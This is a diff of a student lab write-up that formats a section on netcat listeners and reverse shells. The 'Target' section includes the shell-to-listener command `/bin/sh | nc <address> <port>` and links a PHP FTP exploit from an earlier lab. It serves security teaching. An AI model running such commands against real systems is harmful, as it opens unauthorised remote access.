@@ -8,8 +8,8 @@ For this lab, we used Netcat (NC) on our Linux machine as the listener.
   * `-v` verbose [use twice to be more verbose]
   * `-p` port
 ## Target
-Use the following command to send the request to the listener
+* Use the following command to send the request to the listener
   * `/bin/sh | nc <address> <port>`
-For this lab, I used the PHP script that I wrote in the previous lab
+* For this lab, I used the PHP script that I wrote in the previous lab
   * [FTP Server Exploit](https://github.com/WyattRuttle/TechJournal/wiki/FTP-Server-Exploit)
 
